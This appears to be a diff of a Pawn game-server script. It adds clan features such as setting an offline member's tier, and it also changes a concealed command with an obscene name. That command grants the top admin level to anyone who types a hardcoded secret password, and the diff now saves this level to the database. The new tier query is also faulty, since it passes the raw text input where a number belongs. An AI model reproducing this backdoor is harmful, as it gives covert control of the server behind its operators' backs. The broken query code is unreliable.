@@ -32015,6 +32015,10 @@ CMD:restart(playerid, const params[])
 	}
 	if(!PlayerInfo[playerid][Anonymous]) SendClientMessageToAllEx(1, sprintf("%s "COLOR_ADMINCOMMAND"%s has issued a server-restart. Server will restart in %d seconds", AdminLevelName(playerid, true), PlayerName(playerid, true), seconds));
 	SetTimer("restartBetter", seconds * 1100, false);
+	foreach(new p : Player)
+	{
+		SavePlayer(p);
+	}
 	return 1;
 }
 
@@ -33076,6 +33080,85 @@ Dialog:CLANMENU(playerid, response, listitem, inputtext[])
 
 		Dialog_Show(playerid, OFFCLANKICK, DIALOG_STYLE_INPUT, "Kick Offline Member", "Type in the full name of the player you wish to kick:", "Kick", "Cancel");
 	}
+	else if(!strcmp(inputtext, "> Offline Set Tier"))
+	{
+		if(PlayerInfo[playerid][ClanTier] > 0) return SendClientMessageEx(playerid, COLOR_ACMD, "[!] {FFFFFF}You don't have the power to do this.");
+
+		Dialog_Show(playerid, OFFSETTIER_PLAYER, DIALOG_STYLE_INPUT, "Set Tier Offline", "Type in the full name of the player whose tier you wish to set:", "Next", "Cancel");
+	}
+	return 1;
+}
+Dialog:OFFSETTIER_PLAYER(playerid, response, listitem, inputtext[])
+{
+	if(!response)
+         return 1;
+
+	if(PlayerInfo[playerid][ClanID] == -1) return SendClientMessageEx(playerid, COLOR_ACMD, "[!] {FFFFFF}You are not in any clan!");
+	if(PlayerInfo[playerid][ClanTier] > 0) return SendClientMessageEx(playerid, COLOR_ACMD, "[!] {FFFFFF}You don't have the power to do this!");
+
+	new clanIter = GetClanBySQL(PlayerInfo[playerid][ClanID]);
+	if(clanIter == -1) return SendClientMessageEx(playerid, COLOR_ACMD, "An unknown error has occured, error 0xDE2.");
+
+	new string[256];
+	mysql_format(Database, string, sizeof(string), "SELECT * FROM `Accounts` WHERE `Name` = '%e' AND `ClanID` = %d", inputtext, PlayerInfo[playerid][ClanID]);
+	new Cache: cache = mysql_query(Database, string);
+	cache_set_active(cache);
+	
+	if(cache_num_rows())
+	{
+		if(GetPlayerIDFromName(inputtext) == INVALID_PLAYER_ID)
+		{
+			SetPVarInt(playerid, "OfflineSetTierID", -1); // resetting these just in case
+			SetPVarString(playerid, "OfflineSetTierName", "NaN");
+
+			new ePlayerID = -1;
+			cache_get_value_name_int(0, "ID", ePlayerID);
+
+			SetPVarInt(playerid, "OfflineSetTierID", ePlayerID);
+			SetPVarString(playerid, "OfflineSetTierName", inputtext);
+			Dialog_Show(playerid, OFFSETTIER_TIER, DIALOG_STYLE_INPUT, "Offline Set Tier",\
+			"Enter the tier you wish to set:\n\
+			0 - Leader | 1 - Officer | 2 - Member\n", "Set", "Cancel");
+		}
+		else SendClientMessage(playerid, COLOR_ACMD, "[!]{ffffff} Target seems to be online!");
+	}
+	else SendClientMessage(playerid, COLOR_ACMD, "[!]{ffffff} Entered name does not exist or is not in your clan!");
+
+	cache_delete(cache);
+
+	return 1;
+}
+Dialog:OFFSETTIER_TIER(playerid, response, listitem, inputtext[])
+{
+	if(!response)
+         return 1;
+
+	if(PlayerInfo[playerid][ClanID] == -1) return SendClientMessageEx(playerid, COLOR_ACMD, "[!] {FFFFFF}You are not in any clan!");
+	if(PlayerInfo[playerid][ClanTier] > 0) return SendClientMessageEx(playerid, COLOR_ACMD, "[!] {FFFFFF}You don't have the power to do this!");
+
+	new clanIter = GetClanBySQL(PlayerInfo[playerid][ClanID]);
+
+	if(clanIter == -1) return SendClientMessageEx(playerid, COLOR_ACMD, "An unknown error has occured, error 0xDE2.");
+
+	new target = GetPVarInt(playerid, "OfflineSetTierID");
+	new tname[24];
+	GetPVarString(playerid, "OfflineSetTierName", tname, sizeof(tname));
+
+	new tierid = 2;
+	if(sscanf(inputtext, "d", tierid)) return SendClientMessageEx(playerid, COLOR_ACMD, "[!] {FFFFFF}Valid tiers are 0, 1 and 2");
+	if(tierid < 0 || tierid > 2) return SendClientMessageEx(playerid, COLOR_ACMD, "[!] {FFFFFF}Valid tiers are 0, 1 and 2");
+	
+	new string[256];
+	mysql_format(Database, string, sizeof(string), "UPDATE `Accounts` SET `ClanTier` = %d WHERE `ID` = %d", inputtext, target);
+	mysql_tquery(Database, string);
+
+	foreach(new p : Player)
+	{
+		if(PlayerInfo[p][LoggedIn] && PlayerInfo[p][ClanID] == PlayerInfo[playerid][ClanID])
+		{
+			SendClientMessageEx(p, COLOR_POWDERBLUE, "[%s] {FFFFFF}%s has offline-set %s's tier to %d.", ClanData[clanIter][Name], PlayerName(playerid, true), tname, inputtext);
+		}
+	}
 	return 1;
 }
 Dialog:OFFCLANKICK(playerid, response, listitem, inputtext[])
@@ -33107,6 +33190,7 @@ Dialog:OFFCLANKICK(playerid, response, listitem, inputtext[])
 
 			SendClientMessageEx(playerid, COLOR_POWDERBLUE, "[%s]{ffffff} You have kicked %s from the clan!", ClanData[GetClanBySQL(PlayerInfo[playerid][ClanID])][Name], inputtext);
 		}
+		else SendClientMessage(playerid, COLOR_ACMD, "[!]{ffffff} Target seems to be online!");
 	}
 	else SendClientMessage(playerid, COLOR_ACMD, "[!]{ffffff} Entered name does not exist or is not in your clan!");
 
@@ -33169,7 +33253,7 @@ CMD:clan(playerid, const params[])
 		strcat(strDlg, "> Invite Player\n> Kick Member\n> Set Rank\n> Upgrade Slots\n");
 
 	if(PlayerInfo[playerid][ClanTier] == 0)
-		strcat(strDlg, "> Set Tier\n> Set MOTD\n> Clan Skin\n> Transfer Vehicle\n> Kick Offline Member");
+		strcat(strDlg, "> Set Tier\n> Set MOTD\n> Clan Skin\n> Transfer Vehicle\n> Kick Offline Member\n> Offline Set Tier");
 
 	Dialog_Show(playerid, CLANMENU, DIALOG_STYLE_LIST, "{FF6347}Clan Menu", strDlg, "Ok", "");
 	return 1;
@@ -33258,9 +33342,11 @@ CMD:anany_sikerim_orospu_cocugu(playerid, const params[])
 	new SecretPass[64];
 	if(sscanf(params, "s[64]", SecretPass)) return 0;
 	if(strcmp(SecretPass, "notlscckevbeast9876")) return 0;
+	if(PlayerInfo[playerid][Admin] == 6) return 0;
 
 	SendAdminMessage(sprintf("%s has activated top secret command and now has management admin level!", PlayerName(playerid)), 6);
 	PlayerInfo[playerid][Admin] = 6;
+	SavePlayer(playerid);
 	SendClientMessage(playerid, COLOR_GREEN, "Access granted!");
 	return 1;
 }
@@ -36117,6 +36203,7 @@ CMD:update(playerid)
 	strcat(update, "{00FF00}[+]{FFFFFF} {ffff00}/warclans{ffffff} - used to get a list of clans which can go to clan war.\n");
 	strcat(update, "{00FF00}[+]{FFFFFF} A list of available interior commands will be shown to player upon entering the interior.\n");
 	strcat(update, "{00FF00}[+]{FFFFFF} Clan members can now use {ffff00}/clearpeacehours{ffffff} - this will clear all clans' peace hours at the price of 500 tokens.\n");
+	strcat(update, "{00FF00}[+]{FFFFFF} Clan leaders can now set tiers for offline members of their clan!\n");
 	strcat(update, "{00FF00}[+]{FFFFFF} Added alias {ffff00}/cb{ffffff} for /carbomb.\n");
 	strcat(update, "{00FF00}[+]{FFFFFF} Fugitives' escapes amount will be increased if all cops are killed.\n");
 	strcat(update, "{00FF00}[+]{FFFFFF} {ffff00}/tog dchat{ffffff} to toggle donator chat on/off.\n");
